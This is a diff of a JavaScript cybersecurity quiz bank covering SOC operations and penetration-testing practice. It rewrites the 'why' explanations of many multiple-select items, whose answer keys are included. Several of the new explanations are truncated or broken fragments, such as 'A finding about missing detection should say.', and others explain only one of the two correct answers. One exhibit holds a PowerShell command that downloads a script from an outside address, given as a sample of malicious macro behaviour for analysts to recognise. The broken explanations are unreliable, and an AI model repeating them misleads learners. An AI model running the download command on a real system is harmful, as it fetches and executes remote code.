     id: 3096, rank: 1, role: "soc", type: "multiple-select", topic: "Tuning Noisy Rules", difficulty: "INTERMEDIATE",
     q: "Which TWO are sound ways to reduce a noisy alert?",
     options: ["Exclude every user in the finance team","Delete the alerts each morning, in most organisations","Disable the rule without telling anyone","Exclude a verified benign source with documented approval","Adjust thresholds using measured data"],
-    correct: [3, 4], why: "Tuning should be justified and documented.",
+    correct: [3, 4], why: "Excluding a verified benign source with approval.",
     hint: "Document it."
   },
   {
@@ -22328,28 +22328,28 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3098, rank: 1, role: "soc", type: "multiple-select", topic: "Lateral Movement Signs", difficulty: "INTERMEDIATE",
     q: "Which TWO observations may indicate lateral movement?",
     options: ["A server receiving its monthly patch","A user opening the internal portal","Remote service tools running from an ordinary user's PC","A printer reporting low toner, as is common in many organisations","A workstation connecting to admin shares on many other workstations"],
-    correct: [2, 4], why: "Workstation-to-workstation admin activity is unusual.",
+    correct: [2, 4], why: "A workstation reaching admin shares on many peers.",
     hint: "Peer to peer."
   },
   {
     id: 3099, rank: 1, role: "soc", type: "multiple-select", topic: "Exfiltration Signs", difficulty: "INTERMEDIATE",
     q: "Which TWO may indicate data exfiltration?",
     options: ["Upload to an unapproved cloud storage service, as a rule","Daily email to the finance team, in most environments","Normal software update downloads, in most environments","Large outbound transfer to a rare external host at night","A patch server contacting the vendor, in most organisations"],
-    correct: [0, 3], why: "Unusual volume or destinations are red flags.",
+    correct: [0, 3], why: "A large night-time transfer to a rare external host.",
     hint: "Odd volume."
   },
   {
     id: 3100, rank: 1, role: "soc", type: "multiple-select", topic: "Hash Lookups", difficulty: "INTERMEDIATE",
     q: "Which TWO statements about file hash lookups are correct?",
     options: ["No match does not prove a file is safe, as a rule","A match to known malware is strong evidence","A hash changes if the file is copied unchanged, as a rule","A missing hash means the file is clean","A file name proves a file is safe, as a rule"],
-    correct: [0, 1], why: "Unknown files can still be malicious.",
+    correct: [0, 1], why: "A match to known malware is strong evidence.",
     hint: "No match, no proof."
   },
   {
     id: 3101, rank: 1, role: "soc", type: "multiple-select", topic: "SOC Time Metrics", difficulty: "INTERMEDIATE",
     q: "Which TWO are common SOC time metrics?",
     options: ["Mean time to respond, as a rule","Mean time to promotion, as a rule","Mean time to detect","Mean time to coffee break","Mean time to ticket numbering"],
-    correct: [0, 2], why: "MTTD and MTTR measure operational speed.",
+    correct: [0, 2], why: "Mean time to detect and mean time to respond are standard measures of SOC speed.",
     hint: "Detect and respond."
   },
   {
@@ -22363,14 +22363,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3103, rank: 1, role: "soc", type: "multiple-select", topic: "DNS Log Value", difficulty: "INTERMEDIATE",
     q: "Which TWO things can DNS logs help an analyst do?",
     options: ["Patch the DNS server","Spot lookups of known malicious domains, as a rule","Decrypt web traffic","Recover deleted emails, although exceptions can occur","Identify which internal host made suspicious queries"],
-    correct: [1, 4], why: "DNS logs show names and sources.",
+    correct: [1, 4], why: "DNS logs show lookups of malicious domains.",
     hint: "Who asked what."
   },
   {
     id: 3104, rank: 1, role: "soc", type: "multiple-select", topic: "Shift Handover Content", difficulty: "INTERMEDIATE",
     q: "Which TWO items belong in a shift handover?",
     options: ["Pending actions and owners, as a rule","Only closed tickets, as a rule","Passwords for shared accounts","Status of open incidents","Personal gossip, as a rule"],
-    correct: [0, 3], why: "Handover should enable continuity.",
+    correct: [0, 3], why: "A handover should give the status of open incidents.",
     hint: "Open work."
   },
   {
@@ -22398,7 +22398,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3108, rank: 2, role: "soc", type: "multiple-select", topic: "PowerShell Visibility", difficulty: "ADVANCED",
     q: "Which TWO logging settings improve PowerShell visibility?",
     options: ["Turning off command-line auditing","Module logging, in many situations","Script block logging","Disabling event forwarding","Clearing logs hourly, in practice"],
-    correct: [1, 2], why: "These record executed content for analysis.",
+    correct: [1, 2], why: "Script block logging and module logging record what PowerShell ran.",
     hint: "Record what ran."
   },
   {
@@ -22406,7 +22406,7 @@ window.CYBERQUIZ_QUESTIONS = [
     exhibit: "WINWORD.EXE (user: j.smith)\n  cmd.exe /c powershell -nop -c iwr http://203.0.113.77/a.ps1\n    powershell.exe",
     q: "Which TWO observations in this process tree are suspicious?",
     options: ["The workstation is running a supported OS","The user opened a file from a shared drive, in practice","The parent process runs under the user's account, as a rule","The shell started a download of a script from the internet, as a rule","A document application launched a command shell"],
-    correct: [3, 4], why: "Office applications rarely spawn shells that fetch content.",
+    correct: [3, 4], why: "A document application launching a shell, which then downloads a script from the internet, is a classic malicious macro pattern.",
     hint: "Office spawning shells."
   },
   {
@@ -22427,7 +22427,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3112, rank: 2, role: "soc", type: "multiple-select", topic: "Evidence Before Reboot", difficulty: "ADVANCED",
     q: "Which TWO steps help preserve volatile evidence?",
     options: ["Capture memory if the case justifies it, in most environments","Reinstall the system immediately, under typical conditions","Power off the host to stop the attack and discard everything","Reboot to see if the issue returns, under typical conditions","Record running processes and network connections first"],
-    correct: [0, 4], why: "Volatile data disappears when power is lost.",
+    correct: [0, 4], why: "Capturing memory where justified and recording running processes.",
     hint: "Volatile first."
   },
   {
@@ -22484,63 +22484,63 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3120, rank: 2, role: "soc", type: "multiple-select", topic: "Incident Severity Classification", difficulty: "ADVANCED",
     q: "Which TWO criteria help classify incident severity?",
     options: ["Day of the week","Business impact on critical services","The analyst's seniority","Length of the ticket title","Whether sensitive data may be exposed"],
-    correct: [1, 4], why: "Severity follows impact and data risk.",
+    correct: [1, 4], why: "Business impact on critical services and possible exposure of sensitive data determine severity.",
     hint: "Impact."
   },
   {
     id: 3121, rank: 3, role: "soc", type: "multiple-select", topic: "Detection as Code Benefits", difficulty: "EXPERT",
     q: "Which TWO are benefits of managing detections as code?",
     options: ["All false positives disappear","Detections no longer need tuning, as a rule","Automated tests before deployment","Analysts can skip documentation","Version history and peer review"],
-    correct: [2, 4], why: "Code practices improve quality and traceability.",
+    correct: [2, 4], why: "Version history with peer review and automated tests improve quality and traceability.",
     hint: "Review and test."
   },
   {
     id: 3122, rank: 3, role: "soc", type: "multiple-select", topic: "Measuring ATT&CK Coverage", difficulty: "EXPERT",
     q: "Which TWO practices make an ATT&CK coverage map credible?",
     options: ["Mark a technique covered because a tool vendor claims support","Test that each detection fires on simulated activity, as a rule","Record data source availability per technique","Hide gaps from reports, as is common in many organisations","Count rules written per technique only"],
-    correct: [1, 2], why: "Coverage should be evidenced.",
+    correct: [1, 2], why: "Testing that each detection fires on simulated activity.",
     hint: "Tested."
   },
   {
     id: 3123, rank: 3, role: "soc", type: "multiple-select", topic: "Purple Team Outputs", difficulty: "EXPERT",
     q: "Which TWO outputs should follow a purple team exercise?",
     options: ["New or improved detections, as a rule","A list of staff to blame","A one-off report with no follow-up, as a rule","A reduced logging scope","A prioritised list of telemetry gaps"],
-    correct: [0, 4], why: "The goal is better defence.",
+    correct: [0, 4], why: "A purple team exercise should yield better detections.",
     hint: "Improve."
   },
   {
     id: 3124, rank: 3, role: "soc", type: "multiple-select", topic: "Telemetry Quality (Select Two)", difficulty: "EXPERT",
     q: "Which TWO factors determine whether telemetry is useful for detection?",
     options: ["Only error messages are kept, as a general rule","Fields are consistent and parsed correctly, as a rule","Every source has a different time zone, as a rule","Logs are stored in the largest possible format","Timestamps are accurate and synchronised"],
-    correct: [1, 4], why: "Quality data supports reliable detection.",
+    correct: [1, 4], why: "Consistently parsed fields and accurate synchronised timestamps make telemetry usable for detection.",
     hint: "Parsed and timed."
   },
   {
     id: 3125, rank: 3, role: "soc", type: "multiple-select", topic: "Reducing False Positives", difficulty: "EXPERT",
     q: "Which TWO approaches reduce false positives without hiding true positives?",
     options: ["Add context fields to the rule logic","Raise thresholds until alerts stop, as a rule","Disable rules after the first false alert","Test changes against historical data","Suppress alerts from all servers"],
-    correct: [0, 3], why: "Measured tuning keeps coverage.",
+    correct: [0, 3], why: "Adding context fields to rule logic and testing changes against historical data reduce noise without hiding true positives.",
     hint: "Context and testing."
   },
   {
     id: 3126, rank: 3, role: "soc", type: "multiple-select", topic: "Threat Intel Integration (Select Two)", difficulty: "EXPERT",
     q: "Which TWO are good ways to integrate threat intelligence into detection?",
     options: ["Load every public feed without review, under typical conditions","Block on low-confidence indicators automatically, as a rule","Never expire indicators, as is common in many organisations","Track hit rates to retire stale indicators, as a general rule","Prioritise intelligence relevant to your sector and technology"],
-    correct: [3, 4], why: "Relevance and lifecycle matter.",
+    correct: [3, 4], why: "Prioritising intelligence relevant to your sector.",
     hint: "Relevant."
   },
   {
     id: 3127, rank: 3, role: "soc", type: "multiple-select", topic: "UEBA Value and Limits", difficulty: "EXPERT",
     q: "Which TWO statements about user and entity behaviour analytics are correct?",
     options: ["It needs good data and tuning to avoid noise, as a rule","It works without baseline data","It can highlight deviations from a baseline","It removes the need for analysts, in practice","It never produces false positives, as a rule"],
-    correct: [0, 2], why: "Behavioural analytics need context.",
+    correct: [0, 2], why: "UEBA can highlight deviations from a baseline but needs good data.",
     hint: "Baseline."
   },
   {
     id: 3128, rank: 3, role: "soc", type: "multiple-select", topic: "Case Management Quality", difficulty: "EXPERT",
     q: "Which TWO features improve SOC case management?",
     options: ["Separate tools per analyst, as a rule","Links between related alerts and cases","No audit trail","Consistent fields and tags for reporting, as a rule","Free text only with no structure, as a rule"],
-    correct: [1, 3], why: "Structure enables learning.",
+    correct: [1, 3], why: "Consistent fields and tags support reporting.",
     hint: "Structure."
   },
   {
@@ -22568,21 +22568,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3132, rank: 3, role: "soc", type: "multiple-select", topic: "Post-Incident Review (Select Two)", difficulty: "EXPERT",
     q: "Which TWO outcomes should a post-incident review produce?",
     options: ["A report kept secret from responders, as a rule","A single person to blame, as a rule","No change to processes, as a rule","Updates to detections or playbooks","Tracked actions with owners and dates"],
-    correct: [3, 4], why: "Reviews should improve capability.",
+    correct: [3, 4], why: "A review should produce tracked actions with owners.",
     hint: "Fix and learn."
   },
   {
     id: 3133, rank: 3, role: "soc", type: "multiple-select", topic: "Alert Volume Capacity", difficulty: "EXPERT",
     q: "Which TWO approaches help a SOC cope with rising alert volume?",
     options: ["Review which rules produce the least value","Ignore low severity alerts entirely","Hire without changing processes only, as a rule","Turn off collection, although exceptions can occur","Automate low-risk enrichment and closure criteria"],
-    correct: [0, 4], why: "Reduce noise and effort.",
+    correct: [0, 4], why: "Automating low-risk enrichment and closure criteria.",
     hint: "Reduce noise."
   },
   {
     id: 3134, rank: 3, role: "soc", type: "multiple-select", topic: "Red Team Findings Use", difficulty: "EXPERT",
     q: "Which TWO ways should a SOC use red team results?",
     options: ["Share details with the whole company, as a general rule","File them without action","Measure detection and response time during the exercise","Treat them as a score against analysts, as a general rule","Convert gaps into detection requirements"],
-    correct: [2, 4], why: "Findings should improve defence.",
+    correct: [2, 4], why: "Turning gaps into detection requirements.",
     hint: "Improve detection."
   },
   {
@@ -22596,14 +22596,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3136, rank: 4, role: "soc", type: "multiple-select", topic: "SOC Operating Models", difficulty: "EXPERT",
     q: "Which TWO considerations matter when choosing between in-house and outsourced monitoring?",
     options: ["Total cost and ability to retain skills","The number of conference stickers, as a rule","Required response authority and integration, as a rule","Whether the office has plants, as a rule","The vendor's logo colours"],
-    correct: [0, 2], why: "Decide based on capability, control and cost.",
+    correct: [0, 2], why: "Required response authority and integration, plus cost and ability to retain skills, drive the in-house versus outsourced choice.",
     hint: "Control and cost."
   },
   {
     id: 3137, rank: 4, role: "soc", type: "multiple-select", topic: "Metrics That Mislead", difficulty: "EXPERT",
     q: "Which TWO SOC metrics can mislead if used alone?",
     options: ["Time to contain confirmed incidents","Number of alerts closed, under typical conditions","Percentage of incidents with root cause found","Detection coverage tested against techniques","Number of rules deployed, as a general rule"],
-    correct: [1, 4], why: "Volume measures can reward the wrong behaviour.",
+    correct: [1, 4], why: "Alerts closed and rules deployed measure volume, which can reward the wrong behaviour.",
     hint: "Volume."
   },
   {
@@ -22624,14 +22624,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3140, rank: 4, role: "soc", type: "multiple-select", topic: "Analyst Wellbeing", difficulty: "EXPERT",
     q: "Which TWO measures reduce analyst burnout?",
     options: ["Cancel training to save time","Reward only ticket counts, as a general rule","Reduce repetitive low-value alerts","Rotate shifts and on-call duties fairly","Remove all breaks during incidents"],
-    correct: [2, 3], why: "Sustainable operations protect quality.",
+    correct: [2, 3], why: "Fair rotation of shifts and on-call duties.",
     hint: "Sustainable."
   },
   {
     id: 3141, rank: 4, role: "soc", type: "multiple-select", topic: "Automation Governance", difficulty: "EXPERT",
     q: "Which TWO are governance controls for SOC automation?",
     options: ["Peer review of playbook changes, as a general rule","Allow any analyst to edit production playbooks silently","Disable rollback","Audit trail of automated actions, although exceptions can occur","Hide automation from managers"],
-    correct: [0, 3], why: "Automation needs oversight.",
+    correct: [0, 3], why: "Peer review of playbook changes and an audit trail of automated actions keep automation controlled.",
     hint: "Review and trace."
   },
   {
@@ -22645,7 +22645,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3143, rank: 4, role: "soc", type: "multiple-select", topic: "SOC Maturity Assessment", difficulty: "EXPERT",
     q: "Which TWO actions give a SOC maturity assessment value?",
     options: ["Compare yourself with the most advanced SOC, as a rule","Keep results private from leadership","Score only whether documents exist, although exceptions can occur","Use findings to set a funded improvement plan","Assess outcomes such as detection and response performance"],
-    correct: [3, 4], why: "Assess real capability.",
+    correct: [3, 4], why: "Assessing outcomes such as detection.",
     hint: "Outcomes."
   },
   {
@@ -22659,21 +22659,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3145, rank: 4, role: "soc", type: "multiple-select", topic: "Intelligence Sharing", difficulty: "EXPERT",
     q: "Which TWO considerations apply when sharing threat intelligence?",
     options: ["Publish unverified accusations","Remove sensitive internal details","Share raw customer data for context","Ignore legal advice, in most organisations","Use agreed handling markings, as a rule"],
-    correct: [1, 4], why: "Share safely.",
+    correct: [1, 4], why: "Removing sensitive internal details.",
     hint: "Handling."
   },
   {
     id: 3146, rank: 4, role: "soc", type: "multiple-select", topic: "Exercise Programme Design", difficulty: "EXPERT",
     q: "Which TWO features make a SOC exercise programme effective?",
     options: ["The same scenario every time, in most cases","Scenarios based on realistic risks","Follow-up actions tracked to completion","Excluding leaders, as a general rule","Exercises with no debrief, in practice"],
-    correct: [1, 2], why: "Exercises must lead to improvement.",
+    correct: [1, 2], why: "Scenarios based on realistic risks and follow-up actions tracked to completion make exercises effective.",
     hint: "Realistic."
   },
   {
     id: 3147, rank: 4, role: "soc", type: "multiple-select", topic: "Security Budget Case (Select Two)", difficulty: "EXPERT",
     q: "Which TWO arguments strengthen a SOC budget request?",
     options: ["Show measured performance gaps","Ask for the same as last year without data","Link spend to specific risks reduced","Quote vendor marketing numbers only, as a rule","Avoid describing outcomes, in practice"],
-    correct: [0, 2], why: "Evidence persuades.",
+    correct: [0, 2], why: "Linking spend to specific risks reduced.",
     hint: "Risk and gaps."
   },
   {
@@ -22708,21 +22708,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3152, rank: 0, role: "pentest", type: "multiple-select", topic: "Rules of Engagement Contents", difficulty: "BEGINNER",
     q: "Which TWO items belong in the rules of engagement?",
     options: ["A guarantee that systems will never be affected","Permitted and prohibited activities","Emergency contacts for both sides, in practice","A promise that no findings will be reported","The tester's personal social media, as a rule"],
-    correct: [1, 2], why: "Rules set limits and communication paths.",
+    correct: [1, 2], why: "Rules of engagement set permitted and prohibited activities and emergency contacts for both sides.",
     hint: "Limits and contacts."
   },
   {
     id: 3153, rank: 0, role: "pentest", type: "multiple-select", topic: "Authorisation Basics", difficulty: "BEGINNER",
     q: "Which TWO things should be in place before testing begins?",
     options: ["Verbal approval from any employee","An agreed scope document, under typical conditions","A guess about which systems are in scope","Permission from the tester's colleague, in most cases","Written authorisation from someone with authority"],
-    correct: [1, 4], why: "Authority and scope protect both parties.",
+    correct: [1, 4], why: "Written authorisation from someone with authority.",
     hint: "In writing."
   },
   {
     id: 3154, rank: 0, role: "pentest", type: "multiple-select", topic: "Report Audiences", difficulty: "BEGINNER",
     q: "Which TWO audiences should a penetration test report serve?",
     options: ["Attackers looking for a guide","Only the public, under typical conditions in practice","Technical staff who need clear steps to fix issues","Only the testers themselves, in most organisations","Executives who need business impact in plain language"],
-    correct: [2, 4], why: "A report serves decision makers and engineers.",
+    correct: [2, 4], why: "A report should give executives plain-language business impact.",
     hint: "Two audiences."
   },
   {
@@ -22750,7 +22750,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3158, rank: 0, role: "pentest", type: "multiple-select", topic: "Testing Perspectives", difficulty: "BEGINNER",
     q: "Which TWO statements about test perspectives are correct?",
     options: ["Grey-box testing means no scope is needed","White-box testing gives testers detailed information such as documentation, as a rule","White-box testing means no information is provided, under typical conditions","Black-box testing starts with little knowledge of the target","Black-box testing gives full source code access"],
-    correct: [1, 3], why: "Perspectives differ by information given.",
+    correct: [1, 3], why: "Black-box testing starts with little knowledge and white-box testing gives detailed information such as documentation.",
     hint: "Information level."
   },
   {
@@ -22771,21 +22771,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3161, rank: 0, role: "pentest", type: "multiple-select", topic: "Typical Deliverables", difficulty: "BEGINNER",
     q: "Which TWO are typical deliverables of a penetration test?",
     options: ["A promise of future testing at no cost","A list of employee passwords, as a general rule","An executive summary, as a general rule","A tool installer for the client network","Detailed findings with remediation advice"],
-    correct: [2, 4], why: "Reports must be useful and safe.",
+    correct: [2, 4], why: "An executive summary and detailed findings with remediation advice are standard deliverables.",
     hint: "Summary and findings."
   },
   {
     id: 3162, rank: 0, role: "pentest", type: "multiple-select", topic: "Safe Credential Reporting", difficulty: "BEGINNER",
     q: "If valid credentials are found during testing, which TWO reporting practices are appropriate?",
     options: ["Report where and how they were exposed","Email them to the whole project team","Include them in clear text in the executive summary","Keep using them after the test ends, as a rule","Redact them in the report, in most environments"],
-    correct: [0, 4], why: "Protect secrets and report the cause.",
+    correct: [0, 4], why: "Redacting credentials and reporting where.",
     hint: "Redact."
   },
   {
     id: 3163, rank: 0, role: "pentest", type: "multiple-select", topic: "Test Window Planning", difficulty: "BEGINNER",
     q: "Which TWO factors should be agreed about the test window?",
     options: ["That testing may occur at random times","Who to contact if a service is affected","That the tester decides without notice","The days and hours when testing may occur","That no contact is needed, in most cases"],
-    correct: [1, 3], why: "Predictable timing reduces disruption.",
+    correct: [1, 3], why: "Agreed days and hours, and who to contact if a service is affected.",
     hint: "Time and contact."
   },
   {
@@ -22793,7 +22793,7 @@ window.CYBERQUIZ_QUESTIONS = [
     exhibit: "IN SCOPE: app.example.test, 10.0.5.0/24\nOUT OF SCOPE: mail.example.test, payroll network 10.0.9.0/24\nWindow: weekdays 22:00-06:00",
     q: "Using this scope table, which TWO targets may be tested?",
     options: ["The whole example.test domain","10.0.9.15, in most cases","mail.example.test","app.example.test, as a rule","10.0.5.0/24, in practice"],
-    correct: [3, 4], why: "Only listed targets are in scope.",
+    correct: [3, 4], why: "Only app.example.test and 10.0.5.0/24 are listed as in scope.",
     hint: "Read the table."
   },
   {
@@ -22807,7 +22807,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3166, rank: 1, role: "pentest", type: "multiple-select", topic: "Validating Scanner Results", difficulty: "INTERMEDIATE",
     q: "Which TWO steps help validate a scanner finding?",
     options: ["Copy the scanner text into the report unchanged","Skip validation to save time, in most environments","Check whether compensating controls reduce exposure","Confirm the affected version or configuration","Assume all high scores are real, as a general rule"],
-    correct: [2, 3], why: "Validation avoids false positives.",
+    correct: [2, 3], why: "Confirming the affected version or configuration.",
     hint: "Confirm."
   },
   {
@@ -22828,21 +22828,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3169, rank: 1, role: "pentest", type: "multiple-select", topic: "Quality Remediation Advice", difficulty: "INTERMEDIATE",
     q: "Which TWO qualities make remediation advice effective?",
     options: ["Specific actions the owner can take, as a general rule","A recommendation to replace the whole system in every case","A suggested way to verify the fix, in most environments","A tool marketing link","A vague instruction to be more secure, in many situations"],
-    correct: [0, 2], why: "Advice must be actionable.",
+    correct: [0, 2], why: "Specific actions the owner can take.",
     hint: "Specific."
   },
   {
     id: 3170, rank: 1, role: "pentest", type: "multiple-select", topic: "Scope Change Handling", difficulty: "INTERMEDIATE",
     q: "Which TWO practices apply when the client wants to add targets mid-test?",
     options: ["Check timing and resource impact","Ignore the original scope, as a rule","Add targets without telling the client","Agree the change in writing","Test immediately on a verbal comment"],
-    correct: [0, 3], why: "Changes need authority.",
+    correct: [0, 3], why: "A change to the target list should be agreed in writing and its timing and effort checked.",
     hint: "Writing."
   },
   {
     id: 3171, rank: 1, role: "pentest", type: "multiple-select", topic: "Social Engineering Rules", difficulty: "INTERMEDIATE",
     q: "Which TWO rules should govern social engineering testing?",
     options: ["Recording personal data without need","Agreed targets and permitted methods, as a rule","No limits on pretexts","A plan for handling sensitive information gathered","Any employee may be tested at any time, as a rule"],
-    correct: [1, 3], why: "Ethics and law matter.",
+    correct: [1, 3], why: "Agreed targets, permitted methods and a plan for handling sensitive information keep social engineering ethical.",
     hint: "Limits."
   },
   {
@@ -22864,35 +22864,35 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3174, rank: 1, role: "pentest", type: "multiple-select", topic: "Report Structure (Select Two)", difficulty: "INTERMEDIATE",
     q: "Which TWO sections should a professional report contain?",
     options: ["A blank appendix","Tester's personal opinions about staff","Findings with risk ratings, in practice","Unredacted secrets, as a general rule","Methodology and scope summary"],
-    correct: [2, 4], why: "Reports document what was done and found.",
+    correct: [2, 4], why: "A professional report contains a methodology and scope summary and findings with risk ratings.",
     hint: "Method and findings."
   },
   {
     id: 3175, rank: 1, role: "pentest", type: "multiple-select", topic: "Cloud Testing Rules", difficulty: "INTERMEDIATE",
     q: "Which TWO points apply to testing cloud environments?",
     options: ["Assume the provider cares about all tests","Follow the provider's testing policy, as a rule","Ignore shared responsibility","Test any tenant on the platform, as a general rule","Confirm which accounts and regions are in scope"],
-    correct: [1, 4], why: "Cloud testing has extra constraints.",
+    correct: [1, 4], why: "Following the provider's testing policy.",
     hint: "Policy and scope."
   },
   {
     id: 3176, rank: 1, role: "pentest", type: "multiple-select", topic: "Handling Personal Data in Tests", difficulty: "INTERMEDIATE",
     q: "Which TWO measures reduce privacy risk when personal data is encountered?",
     options: ["Limit collection to what is necessary","Share extracts by email, in most cases","Store data without access limits","Mask personal data in evidence, as a rule","Copy full databases for convenience"],
-    correct: [0, 3], why: "Minimise exposure.",
+    correct: [0, 3], why: "Collecting only what is necessary and masking personal data in evidence reduce privacy risk.",
     hint: "Minimise."
   },
   {
     id: 3177, rank: 1, role: "pentest", type: "multiple-select", topic: "Deconfliction Planning", difficulty: "INTERMEDIATE",
     q: "Which TWO steps help the SOC tell a test from a real attack?",
     options: ["Agree a contact and process in advance, in most environments","Announce the test to all staff","Use unrelated addresses, as is common in many organisations","Never tell the SOC, under typical conditions in practice","Share the tester source addresses and timing with limited staff"],
-    correct: [0, 4], why: "Deconfliction avoids confusion.",
+    correct: [0, 4], why: "An agreed contact and process, and sharing tester addresses and timing with a limited group, let the SOC tell a test from an attack.",
     hint: "Plan with SOC."
   },
   {
     id: 3178, rank: 1, role: "pentest", type: "multiple-select", topic: "Grouping Findings", difficulty: "INTERMEDIATE",
     q: "Which TWO are good ways to report the same issue found on many hosts?",
     options: ["Omit affected hosts, under typical conditions","Create a separate finding for each host","List every host in the summary, as a rule","Report it once with a list of affected hosts","Describe the root cause"],
-    correct: [3, 4], why: "Group by cause.",
+    correct: [3, 4], why: "Reporting an issue once with the list of affected hosts.",
     hint: "One finding."
   },
   {
@@ -22913,21 +22913,21 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3181, rank: 2, role: "pentest", type: "multiple-select", topic: "Writing a Clear Finding", difficulty: "ADVANCED",
     q: "Which TWO elements make a finding easy to act on?",
     options: ["Only a tool output screenshot, in most organisations","A long background essay, under typical conditions","A plain description of the weakness and its impact","A list of unrelated recommendations","Affected assets and a suggested fix"],
-    correct: [2, 4], why: "Findings should be clear.",
+    correct: [2, 4], why: "A plain description of the weakness and its impact, with affected assets and a suggested fix, lets the owner act.",
     hint: "Impact and fix."
   },
   {
     id: 3182, rank: 2, role: "pentest", type: "multiple-select", topic: "Prioritising Remediation", difficulty: "ADVANCED",
     q: "Which TWO factors help prioritise remediation across findings?",
     options: ["The length of the write-up","The tester's identity","Likelihood and impact together","Exposure of the affected asset","The order they were found"],
-    correct: [2, 3], why: "Risk-based ordering.",
+    correct: [2, 3], why: "Exposure of the affected asset and likelihood with impact together set a sensible order.",
     hint: "Risk."
   },
   {
     id: 3183, rank: 2, role: "pentest", type: "multiple-select", topic: "Production Testing Safety", difficulty: "ADVANCED",
     q: "Which TWO safeguards suit testing production systems?",
     options: ["Testing during peak trading unannounced","Non-disruptive methods and monitoring","Unlimited load testing, as a general rule","Agreed stop conditions","No contact plan, as a general rule"],
-    correct: [1, 3], why: "Protect availability.",
+    correct: [1, 3], why: "Agreed stop conditions and non-disruptive methods with monitoring protect availability.",
     hint: "Stop conditions."
   },
   {
@@ -22955,14 +22955,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3187, rank: 2, role: "pentest", type: "multiple-select", topic: "Mapping to ATT&CK Defensively", difficulty: "ADVANCED",
     q: "Which TWO benefits come from mapping findings to ATT&CK?",
     options: ["Replaces remediation, in many situations","Gives a common language for report readers","Shows which defender detections to improve","Proves an attack will happen","Hides weaknesses, although exceptions can occur"],
-    correct: [1, 2], why: "Mapping connects findings to defence.",
+    correct: [1, 2], why: "Mapping shows which defender detections to improve.",
     hint: "Detections."
   },
   {
     id: 3188, rank: 2, role: "pentest", type: "multiple-select", topic: "Retest Closure Criteria", difficulty: "ADVANCED",
     q: "Which TWO conditions justify closing a finding?",
     options: ["Evidence shows the issue is fixed, as a rule","The finding was hard to explain, as a rule","The deadline passed, in most organisations","The owner confirms the change was deployed","The tester stopped checking"],
-    correct: [0, 3], why: "Closure needs proof.",
+    correct: [0, 3], why: "Evidence that the issue is fixed and owner confirmation that the change was deployed justify closure.",
     hint: "Evidence."
   },
   {
@@ -22977,7 +22977,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3190, rank: 2, role: "pentest", type: "multiple-select", topic: "Detection Validation Goals", difficulty: "ADVANCED",
     q: "Which TWO goals suit a test that validates detection?",
     options: ["Measure time to detect and respond","Check whether activity generated alerts","Avoid telling the SOC afterwards","Prove the SOC is incompetent, in most cases","Bypass logging permanently"],
-    correct: [0, 1], why: "The aim is improvement.",
+    correct: [0, 1], why: "Checking whether activity generated alerts.",
     hint: "Detect and time."
   },
   {
@@ -23026,7 +23026,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3197, rank: 3, role: "pentest", type: "multiple-select", topic: "Legal Considerations", difficulty: "EXPERT",
     q: "Which TWO legal items should be addressed before an intrusive engagement?",
     options: ["Waiver of all laws by the tester","Assume local laws do not apply","Contract and authorisation covering all parties","Rules on third-party and personal data, as a rule","Skip legal review for speed"],
-    correct: [2, 3], why: "Legal clarity matters.",
+    correct: [2, 3], why: "Contracts and authorisation covering all parties.",
     hint: "Authorisation."
   },
   {
@@ -23047,147 +23047,147 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 3200, rank: 3, role: "pentest", type: "multiple-select", topic: "Risk-Tiered Testing Plan", difficulty: "EXPERT",
     q: "Which TWO principles suit a risk-tiered testing programme?",
     options: ["Re-test after major changes","Test critical services more deeply, as a rule","Test every system identically each month","Never test internal systems","Test only what is easy"],
-    correct: [0, 1], why: "Match effort to risk.",
+    correct: [0, 1], why: "Testing critical services more deeply.",
     hint: "Tier."
   },
   {
     id: 3201, rank: 3, role: "pentest", type: "multiple-select", topic: "Supplier Testing Assurance", difficulty: "EXPERT",
     q: "Which TWO checks help assure a supplier's own testing?",
     options: ["Assume small suppliers are safe, as a general rule","Review how critical findings were fixed","Ask for the testing scope and date, as a rule","Accept a statement that testing happens","Ignore the supplier's access to your data"],
-    correct: [1, 2], why: "Assurance needs evidence.",
+    correct: [1, 2], why: "Asking for the testing scope and date.",
     hint: "Evidence."
   },
   {
     id: 3202, rank: 3, role: "pentest", type: "multiple-select", topic: "Measuring Testing Programme Value", difficulty: "EXPERT",
     q: "Which TWO measures show a testing programme is improving security?",
     options: ["Hours spent on testing","Number of reports produced","Time to fix critical findings","Reduction in repeat findings","Number of tools used"],
-    correct: [2, 3], why: "Outcomes matter.",
+    correct: [2, 3], why: "Time to fix critical findings and fewer repeat findings show improvement.",
     hint: "Fix and repeat."
   },
   {
     id: 3203, rank: 3, role: "pentest", type: "multiple-select", topic: "Insider-Style Testing", difficulty: "EXPERT",
     q: "Which TWO design choices suit an insider-style test?",
     options: ["Define the access level the tester starts with","Give permanent administrator access, as a rule","Hide the exercise from legal, in most cases","Allow use of real customer data freely, as a rule","Agree rules for sensitive data"],
-    correct: [0, 4], why: "Define boundaries.",
+    correct: [0, 4], why: "Defining the starting access level and agreeing rules for sensitive data keep insider-style tests controlled.",
     hint: "Access level."
   },
   {
     id: 3204, rank: 3, role: "pentest", type: "multiple-select", topic: "Detection Findings Format", difficulty: "EXPERT",
     q: "Which TWO items should a finding about missing detection include?",
     options: ["The activity that was not detected","The name of the analyst on shift, as a rule","The log or telemetry gap involved","A request to remove monitoring","A guess without evidence"],
-    correct: [0, 2], why: "Show what and why.",
+    correct: [0, 2], why: "A finding about missing detection should say.",
     hint: "Gap."
   },
   {
